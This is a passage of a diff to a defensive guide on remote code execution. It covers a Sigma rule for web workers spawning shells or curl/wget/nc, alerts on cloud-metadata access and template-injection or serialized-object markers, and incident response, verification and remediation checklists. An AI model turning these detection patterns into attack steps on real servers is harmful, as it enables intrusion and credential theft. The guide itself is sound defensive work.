+- **Critical**: Unauthenticated RCE on internet-facing services
+- **High**: Authenticated RCE or unauthenticated RCE requiring interaction
+- **Medium**: RCE requiring specific configuration or low-privilege authentication
+- **Low**: RCE requiring admin access or highly specific conditions
 
-```yaml
-title: Web Server Worker Spawning Shell or Download Utility
-logsource: {category: process_creation, product: linux}
-detection:
-  parent:
-    ParentImage|endswith: ['/nginx', '/apache2', '/httpd', '/php-fpm', '/java', '/node', '/gunicorn']
-  child:
-    Image|endswith: ['/sh', '/bash', '/dash', '/curl', '/wget', '/nc']
-  condition: parent and child
-level: high
-```
-
-Add IIS (`w3wp.exe` spawning `cmd.exe`/`powershell.exe`), media converters spawning interpreters, outbound connections after a child spawn, encoded or long command lines, and shells running from writable upload directories.
-
-Alert on application egress to new or rare destinations, non-standard ports, DNS labels carrying encoded data, `169.254.169.254` or `metadata.google.internal` from workloads that never use them, unexpected LDAP/RMI, new or modified files in web root/upload/temp, executable permissions under upload paths, scheduler/service/startup/SSH-trust changes, and container writes outside volumes. Default-deny egress with an allowlist.
-
-Alert on template delimiters (`{{`, `{%`, `<%`, `#{`) with reflection identifiers (`__class__`, `getRuntime`, `forName`, `T(java.lang`) and on serialized-object prefixes:
-
-| Format | Hex | Base64 |
-|---|---|---|
-| Java serialization | `AC ED 00 05` | `rO0AB` |
-| .NET BinaryFormatter | `00 01 00 00 00 FF FF FF FF` | `AAEAAAD/////` |
-| Python pickle (v4+) | `80 04` / `80 05` | `gASV` |
-| PHP serialized | ASCII `O:`, `a:`, `s:` | — |
-
-Tune against real traffic and allowlist legitimate clients. A WAF is compensating, not a fix. Correlate a 2xx upload, a later request to the uploaded path with a script-like extension, and a child process or outbound connection from the web worker in the same window. Two signals are suspicious; three are an incident.
-
-## Incident response
-
-1. Isolate the host; revoke session tokens and cloud credentials; block confirmed destinations; snapshot containers and VMs before power-off.
-2. Preserve process trees, command lines, modules, connections, scheduled tasks, image digests, and web/proxy/DNS/auth logs with hashes and UTC timestamps.
-3. Trace from the earliest suspicious process or file write back to the request and sink; check for a second vector.
-4. Rebuild from a known-good image; patch the component and sink; rotate reachable secrets; redeploy with least privilege and egress restrictions.
-5. Review scheduler entries, services, startup scripts, images, CI/CD, IAM roles, and deploy keys for persistence; record root cause, detection gap, and time to detect/contain.
-
-## Verify
-
-1. Deploy the fixed build to staging with a test account you own.
-2. Use a canary endpoint that returns `CANARY-OK` plus the literal input; it must not pass input to an interpreter.
-3. Send filename metacharacters, template delimiters, and a serialized-object prefix; confirm rejection or literal echo.
-4. Upload mismatched extension/content type and confirm rejection; upload a valid file and confirm re-encoding, storage outside the web root, and attachment serving; upload an archive with `..` and confirm refusal and logging.
-5. Replay a rejected request and confirm the detection raises a ticket; in a lab you own, start a benign child process from the worker and confirm the parent-child link appears in telemetry.
-
-Do not deploy shells, execute commands through the application, chain to container escape, establish persistence, or exfiltrate data.
-
-## Remediate
-
-- [ ] Inventory interpreters and sinks; document reachability and validation.
-- [ ] Replace shell strings with fixed argv; allowlist arguments; block leading `-`.
-- [ ] Remove `eval`/`Function`/`exec` from request paths.
-- [ ] Keep template source fixed; pass input as context; enable sandboxes.
-- [ ] Replace native deserialization with schema-validated JSON; allowlist classes if it remains.
-- [ ] Use safe YAML/XML loaders; disable DTDs and external entities.
-- [ ] Enforce upload size, extension, content-type, magic-byte, and re-encoding controls; store outside the web root.
-- [ ] Isolate file processing with no network, non-root, read-only filesystem, seccomp, and resource limits.
-- [ ] Extract archives with canonical path checks, symlink rejection, and size caps.
-- [ ] Maintain an SBOM; run dependency scanners in CI; set a patch SLA.
-- [ ] Add process, network, file, and request detections; enforce default-deny egress.
-- [ ] Add SAST/code-review rules and re-run canary verification after changes.
-
-## References
-
-- CWE-78, CWE-94, CWE-502, CWE-1336; OWASP Top 10 A03/A08; NIST SP 800-53 SI-10; MITRE ATT&CK T1190.
